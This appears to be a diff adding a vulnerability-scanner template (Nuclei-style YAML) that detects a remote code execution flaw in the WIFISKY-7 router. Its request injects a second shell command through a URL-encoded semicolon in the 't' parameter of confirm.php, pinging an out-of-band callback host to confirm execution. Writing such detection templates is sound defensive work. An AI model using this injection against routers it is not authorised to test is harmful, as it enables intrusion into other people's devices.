@@ -1,0 +1,27 @@
+id: wifisky7-rce
+info:
+  name: WIFISKY-7 Layer Flow Control Router - Remote Code Execution
+  severity: high
+  tags:
+  - wifisky
+  - rce
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/notice/confirm.php?t=%3bping+-c+3+{{interactsh-url}}'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: all
+    condition: or
+    words:
+    - dns
+  - type: word
+    part: header
+    condition: or
+    words:
+    - L7Engine
+  - type: status
+    status:
+    - 200
